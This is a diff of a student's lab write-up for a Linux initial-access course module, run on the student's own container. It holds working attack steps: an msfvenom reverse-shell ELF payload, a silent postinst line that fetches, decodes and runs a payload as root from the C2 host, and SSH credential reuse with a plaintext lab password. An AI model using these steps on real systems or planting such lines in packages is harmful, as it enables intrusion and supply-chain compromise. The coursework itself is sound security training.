@@ -1,204 +1,162 @@
-# SEC-335 Module: Initial Access on Linux
+# SEC-335 Initial Access on Linux
  
-In this lab I took the initial-access techniques we built against Windows in earlier modules and ported them to Linux. Working only on my own assigned lab container, I opened three footholds: a backdoored ELF application caught over Meterpreter, a tampered `.deb` package that calls back on install, and credential reuse over SSH with Metasploit's `ssh_login`. All work stayed inside the shared-host ground rules, and I reverted every change before submitting.
+In this lab I ported the initial-access techniques from the Windows modules to Linux, working against my own assigned container **ws-21** from my Kali VM. I opened three footholds — a backdoored ELF application caught over Meterpreter, a tampered `.deb` package whose install-time script calls back as **root**, and credential reuse over SSH with Metasploit's `ssh_login` — then verified all three and reverted every change.
  
-**Target:** my assigned container `ws-NN` (replace with your number)
-**C2 host:** my Kali VM at `192.168.77.60`
-**Lab server:** `192.168.77.50`
-**Accounts used:** course accounts (sudo: `tcarpenter`, `rnovelli`, `nkatz`), shared lab password
-**Techniques covered:** ELF payload delivery, Debian package tampering (`postinst`), SSH credential reuse
+**Target container:** `ws-21` (`192.168.77.50`)
+**C2 / attacker (Kali):** `192.168.77.60`
+**Access method:** EasyTier mesh VPN (the jump-box access was retired this week — per the announcement we connect from our Kali VMs, and EasyTier puts Kali, the lab server, and the container on one private `192.168.77.0/24` network)
+**Payload callback port:** `4444` · **Staging HTTP port:** `8000`
  
-## Lesson 1: The lab and ground rules
+## Lesson 1: The lab, ground rules, and EasyTier
  
-All 25 containers run on one shared host, reachable through a single jump host with a port-per-container mapping. Before any attack work I brought my container, the lab server, and my Kali VM onto the same private EasyTier network.
+Access changed this module: instead of SSHing through a jump host, I brought my Kali VM onto the lab's private network with EasyTier, which then let me reach `ws-21` at its `192.168.77.x` address over the tunnel.
  
-Install EasyTier:
- 
+Installed EasyTier on Kali:
 ```bash
-curl -fsSL "https://github.com/EasyTier/EasyTier/blob/main/script/install.sh?raw=true" | sudo bash -s install
+curl -sSL "https://github.com/EasyTier/EasyTier/blob/main/script/install.sh?raw=true" -o /tmp/et-install.sh
+sudo bash /tmp/et-install.sh install
 ```
  
-Stop and remove the service the installer sets up, so I can drop in the course service file:
- 
+The installer ships a `easytier@default` instance on the default network/port, so I replaced it with my course service file (which pins Kali to `192.168.77.60` on network `ws-21` with the shared secret and the public relay):
 ```bash
-sudo systemctl stop easytier@.service
-sudo systemctl disable easytier@.service
-sudo systemctl remove easytier@.service
-sudo rm -f /etc/systemd/system/easytier@.service
-```
- 
-Copy my course service file into place (filename is mine — `duane-dunston-easytier.service` is the lab example), reload systemd, enable, and start it:
- 
-```bash
-sudo cp duane-dunston-easytier.service /etc/systemd/system/easytier.service
+sudo cp ~/Downloads/logan-savage-easytier.service /etc/systemd/system/easytier.service
 sudo systemctl daemon-reload
 sudo systemctl enable easytier.service
 sudo systemctl start easytier.service
-sudo systemctl status easytier.service
 ```
  
-Then confirm three peers were up:
- 
+**Snag worth recording:** my service kept crash-looping with `failed to listen on tcp://0.0.0.0:11010 — Address in use (os error 98)`. The installer's `easytier@default` was already bound to `11010`. Stopping it freed the port:
 ```bash
+sudo systemctl stop easytier@default
+sudo systemctl disable easytier@default
+sudo systemctl reset-failed easytier.service
+sudo systemctl restart easytier.service
 sudo easytier-cli peer
 ```
  
-| ipv4 | hostname | role |
-|------|----------|------|
-| 192.168.77.50 | lab server | Week 7 / Week 9 server |
-| 192.168.77.60 | kali | my C2 host |
-| 192.168.77.xx | ws-NN | my container |
+Peers came up: my Kali at `192.168.77.60`, the lab server, and the `ws-21` network nodes.
  
-I also confirmed `sshd` was running on Kali so the credential-reuse task later had a listener to hit:
- 
-```bash
-ps -ef | grep sshd
-```
- 
-If it isn't installed/enabled (no `sshd: /usr/sbin/sshd -D [listener]` line), install and start it, then re-check with the `ps` command above:
- 
-```bash
-sudo apt update
-sudo apt install openssh-server
-sudo systemctl enable ssh
-sudo systemctl start ssh
-```
- 
-**Ground rules I worked under:** stay on my own container, never touch the host or a classmate's system, and keep every payload small and one-shot — write once, exit, no loops, no resource exhaustion. Initial access is the kill-chain stage that earns the first foothold; everything after (enumeration, privesc, persistence) starts from it.
- 
-<!-- screenshot: easytier-cli peer output showing three peers -->
+<!-- 01_lesson1_easytier_peers.png -->
  
 ## Lesson 2: Backdoor an application (ELF)
  
-The Windows lab used `msfvenom -f exe`; the only change on Linux is the format flag, because ELF is Linux's native executable format the way PE is Windows'.
+The only change from the Windows lab is the format flag — `-f elf` instead of `-f exe`, because ELF is Linux's native executable format.
  
+**On Kali** — generate the payload and stage it:
 ```bash
-msfvenom -p linux/x64/meterpreter/reverse_tcp \
-  LHOST=192.168.77.60 LPORT=<C2_PORT> -f elf -o backdoor
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=4444 -f elf -o backdoor
+python3 -m http.server 8000
 ```
+Handler, in a second Kali terminal:
+```bash
+msfconsole -q -x "use exploit/multi/handler; set payload linux/x64/meterpreter/reverse_tcp; set LHOST 192.168.77.60; set LPORT 4444; run"
+```
+**On ws-21** — pull and run it:
+```bash
+curl http://192.168.77.60:8000/backdoor -o /tmp/backdoor
+chmod +x /tmp/backdoor
+/tmp/backdoor &
+```
+Caught **Meterpreter session 1** (`192.168.77.60:4444 -> 192.168.77.50:50086`), running as `tcarpenter` — the user who executed it.
  
-Flow, unchanged from the Windows version: generate the payload, stage it on the C2 host with `python3 -m http.server`, pull and execute it on `ws-NN`, and catch the session in my handler.
+`hostname` and `whoami` return "Unknown command" at the `meterpreter >` prompt (they aren't Linux-Meterpreter commands), so I dropped to a `shell` to run them, which returned `ws-21` / `tcarpenter`.
  
-**Deliverable:** screenshot of `hostname` run inside the Meterpreter session.
+<!-- 02_lesson2_meterpreter_hostname.png -->
  
-<!-- screenshot: meterpreter session with hostname output -->
+### Enumeration: which commands cross over
  
-### Which commands cross over
+I ran six Meterpreter enumeration commands against the Linux session:
  
-Linux Meterpreter and Windows Meterpreter share a name and little else. I ran the six enumeration commands from the Windows lab against the Linux session and recorded what happened.
+| Meterpreter command | Worked on Linux? | Notes |
+|---|:--:|---|
+| `sysinfo` | **Y** | `ws-21`, Ubuntu 22.04, x64, Meterpreter `x64/linux` — identical behavior |
+| `getuid` | **Y** | `Server username: tcarpenter` |
+| `getpid` | **Y** | PID of the `/tmp/backdoor` process |
+| `ps` | **Y** | Full process list, but the `Path` column is empty — thinner output than Windows |
+| `ipconfig` | **Y** | Lists `lo`, `tun0 = 192.168.77.50` (the EasyTier tunnel I attacked over), `eth0 = 192.168.200.31` |
+| `hashdump` | **N** | Requires the `priv` extension; `load priv` fails — *"not supported by this Meterpreter type (x64/linux)"*. Windows-only. |
  
-| Meterpreter command | Worked on Linux? (Y/N) | Notes |
-|---------------------|:----------------------:|-------|
-| `sysinfo` | | |
-| `getuid` | | |
-| `ps` | | |
-| `ifconfig` / `ipconfig` | | |
-| `getsystem` | | |
-| `hashdump` | | |
+The takeaway: the payload-level info commands cross over, but `hashdump` depends on the Windows `priv` extension, so it's absent on Linux.
  
-<!-- fill each row with Y/N and what you observed -->
+<!-- 03_lesson2_enum_1_sysinfo_getuid_getpid.png -->
+<!-- 03_lesson2_enum_2_ps.png -->
+<!-- 03_lesson2_enum_3_hashdump.png -->
+<!-- 03_lesson2_enum_4_ipconfig.png -->
  
 ## Lesson 3: Backdoor a .deb package
  
-Debian packages can carry maintainer scripts that `dpkg` runs at install time, and `postinst` runs **as root** after files are unpacked — which is why a tampered package is good cover. I used a real application package (Wave Terminal, `waveterm-linux-amd64-0.14.5.deb`) and added a callback to its post-install script on my own container.
+Debian maintainer scripts run at install time, and `postinst` runs **as root** under `dpkg -i` — so a payload hidden there executes with root privileges. I used a small real package (`cowsay`) so the rebuild is instant.
  
-**Unpack** the package into a directory tree (`DEBIAN/` holds the control files and maintainer scripts; everything else is the filesystem payload):
- 
+**On Kali** — base64-encode the ELF so it crosses as text (served by the same `:8000` staging):
 ```bash
-dpkg-deb -R waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5
-cd waveterm-linux-amd64-0.14.5/DEBIAN/
-ls
-```
- 
-**Stage** the payload on the C2 host, base64-encoded so it crosses the network as text:
- 
-```bash
-# on the C2 host
 base64 backdoor > y.b
-python3 -m http.server 4000
 ```
- 
-**Append** the callback line to `postinst`. The line has to return immediately and stay silent so the install looks normal — each piece has a job:
- 
-- `curl --silent http://192.168.77.60:4000/y.b` pulls the encoded payload from the C2; `2>/dev/null` drops curl's errors.
-- `base64 -d > /dev/shm/runrun` decodes straight to a file, so no raw binary sits in a staging dir.
-- `/dev/shm` is tmpfs (RAM-backed) — the file never touches disk and clears on reboot, which is what makes it a *fileless* drop.
-- `chmod +x` makes it runnable; `>/dev/null 2>&1` hides its output (stdout redirected first, then stderr follows it).
-- the trailing `&` backgrounds the chain so `postinst` finishes right away.
-**Back up** the clean package, since rebuilding overwrites the original name:
- 
+**On ws-21** — unpack, add the silent callback to `postinst`, rebuild, install:
 ```bash
-cd ../../
-mv waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5.deb.bk
+dpkg-deb -R cowsay_3.03+dfsg2-8_all.deb cowsay_mod
+printf '#!/bin/sh\n' > cowsay_mod/DEBIAN/postinst
+echo 'curl --silent http://192.168.77.60:8000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &' >> cowsay_mod/DEBIAN/postinst
+chmod 0755 cowsay_mod/DEBIAN/postinst
+mv cowsay_3.03+dfsg2-8_all.deb cowsay_3.03+dfsg2-8_all.deb.bk
+dpkg-deb -b cowsay_mod cowsay_3.03+dfsg2-8_all.deb
+sudo dpkg -i cowsay_3.03+dfsg2-8_all.deb
 ```
  
-**Rebuild** (takes a few minutes), start the Metasploit listener, then **install** and watch for the callback:
+Each piece of the `postinst` line does one job: `curl --silent … | base64 -d > /dev/shm/runrun` pulls and decodes the payload into RAM-backed `/dev/shm` (fileless — never touches disk); `chmod +x` makes it runnable; `>/dev/null 2>&1` silences it; and the trailing `&` backgrounds it so the installer returns immediately and stays clean.
  
-```bash
-dpkg-deb -b waveterm-linux-amd64-0.14.5
-sudo dpkg -i waveterm-linux-amd64-0.14.5.deb
-```
+The install output was completely normal (`Unpacking → Setting up cowsay → Processing triggers`) with no trace of the payload, and the handler caught a new session — this time **`root @ ws-21`**, because `postinst` ran as root. Same payload as Lesson 2, far higher privileges — that's why attackers hide in packages.
  
-If nothing comes back, the silent line is the first suspect — a wrong URL or port fails quietly by design, so I tested the `curl` part by hand before blaming the handler.
- 
-**Clean up** after the test:
- 
-```bash
-sudo rm -f /dev/shm/runrun
-```
- 
-**Deliverable:** video of installing the `.deb` and the session connecting back to the C2.
- 
-<!-- video link: deb install + callback -->
+<!-- video: 04_lesson3_deb_callback.mp4 -->
+<!-- 04b_lesson3_sessions_root_callback.png -->
  
 ## Lesson 4: Stolen credentials (ssh_login)
  
-Password reuse is a quiet way in — people repeat credentials across accounts and machines. This task plays that role against my own container with the course account I already hold. The tooling is a choice; Metasploit's `auxiliary/scanner/ssh/ssh_login` automates host + port + credential SSH attempts.
- 
-I loaded the module, ran `show options` first (most failed runs are an unset value), set `RHOSTS`, the SSH port, `USERNAME`, and `PASSWORD`, then ran it and confirmed a session opened.
+Reused credentials are a quiet way in. I pointed Metasploit's `ssh_login` at my own container with the course account I already hold.
  
 ```
 use auxiliary/scanner/ssh/ssh_login
 show options
-set RHOSTS <ws-NN host>
-set RPORT <ssh port>
-set USERNAME <course user>
-set PASSWORD <lab password>
+set RHOSTS 192.168.77.50
+set RPORT 22
+set USERNAME tcarpenter
+set PASSWORD ChamplainPickles1
 run
 sessions
 ```
  
-**Deliverable:** screenshot of the `sessions` output.
+`run` reported `Success: 'tcarpenter:ChamplainPickles1'` and opened **session 4** (`Type: shell`), with `id` confirming `uid=1001(tcarpenter) … groups=…,27(sudo)` on `ws-21`. Running `show options` first is the habit the lesson is after — most failed runs are an unset value. (My first attempt had `RHOSTS` set to the wrong host and returned no session, which was a good reminder to check `show options`.)
  
-<!-- screenshot: sessions list showing the ssh_login session -->
+<!-- 05_lesson4_ssh_login_sessions.png -->
  
 ## Lesson 5: Verify, document, clean up
  
-I worked down the checklist before writing anything up — every row true on my own container.
+Verification checklist — all true on ws-21:
  
-| Check | Command / action | Expected result |
-|-------|------------------|-----------------|
-| ELF payload session | Meterpreter from Lesson 2 | Session open on `ws-NN` |
-| Enumeration table | Lesson 2 table | Six rows filled with Y/N + notes |
-| Backdoored `.deb` | Install output + C2 handler | Install silent, session arrives |
-| `ssh_login` session | Module from Lesson 4 | Shell/session as a course user |
-| Payload removed | `sudo rm -f /dev/shm/runrun` | No `runrun` under `/dev/shm` |
-| No strays | `ps aux` on the container | No leftover payload processes |
+| Check | Result |
+|---|---|
+| ELF payload session | ✅ session 1, `tcarpenter @ ws-21` |
+| Enumeration table | ✅ six rows filled (5 Y / 1 N) |
+| Backdoored `.deb` | ✅ install silent, session arrived as **root** |
+| `ssh_login` session | ✅ session 4, shell as `tcarpenter` (sudo) |
+| Payload removed | ✅ `/dev/shm/runrun` deleted |
+| No strays | ✅ `ps aux` shows no payload processes |
  
-**Teardown:** removed the payload file, closed all sessions, stopped the handler, and reinstalled the clean package from `.deb.bk` so the container was back to its original state before I handed it in.
+Teardown:
+```bash
+# ws-21
+sudo rm -f /dev/shm/runrun
+ps aux | grep -iE 'runrun|backdoor' | grep -v grep || echo "No payload processes running"
+sudo dpkg -r cowsay
+rm -f /tmp/backdoor
+# Kali (msfconsole)
+sessions -K
+jobs -K
+```
  
-## Deliverables
- 
-| # | Deliverable | Where |
-|---|-------------|-------|
-| 1 | `hostname` via Meterpreter (Lesson 2) | screenshot above |
-| 2 | Enumeration cross-over table | Lesson 2 table |
-| 3 | `.deb` install + C2 callback | video above |
-| 4 | `ssh_login` sessions output | screenshot above |
-| 5 | Clean container (payload removed, package reverted) | Lesson 5 checklist |
+<!-- 06_lesson5_cleanup_dev_shm.png -->
+<!-- 06_lesson5_cleanup_no_strays.png -->
+<!-- 06b_kali_teardown_sessions_jobs_killed.png -->
  
 ## Reflection
  
-<!-- A few sentences: which foothold was most reliable, what differed from the Windows versions
-(especially which Meterpreter commands didn't cross over), and what the silent postinst taught you
-about why package tampering is hard to spot at install time. -->
+Two things stood out. First, most of the time went to the EasyTier access change, not the attacks — the service kept crash-looping until I spotted `Address in use (os error 98)` in `journalctl` and realized the installer's `easytier@default` was already holding port `11010`; reading the log down to the actual error line was what fixed it. Second, the clearest lesson of the three footholds is the privilege difference: the ELF ran as whatever user launched it (`tcarpenter`), but the `.deb`'s `postinst` runs as root during `dpkg -i`, so the package backdoor handed me a root session for the same payload — which is exactly why package tampering is such effective cover.
